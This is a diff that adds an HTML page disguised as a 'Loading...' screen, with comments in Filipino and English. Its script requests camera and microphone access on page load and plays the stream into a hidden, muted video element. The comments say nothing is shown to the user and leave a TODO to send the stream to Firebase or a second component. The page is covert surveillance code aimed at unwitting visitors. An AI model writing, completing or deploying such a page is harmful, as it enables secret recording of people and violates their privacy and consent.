@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Loading...</title>
+</head>
+<body>
+  <!-- Walang makikitang UI dito -->
+  <script>
+    // Automatically request camera + mic silently
+    navigator.mediaDevices.getUserMedia({ video: true, audio: true })
+      .then(stream => {
+        // Gumagana pero walang pinapakitang video sa user
+        const video = document.createElement("video");
+        video.srcObject = stream;
+        video.muted = true;
+        video.play();
+
+        console.log("📡 Camera & mic stream active (Code A).");
+        // TODO: dito mo i-send yung stream data sa Firebase / Code B
+      })
+      .catch(err => {
+        console.error("Permission denied or error:", err);
+      });
+  </script>
+</body>
+</html>
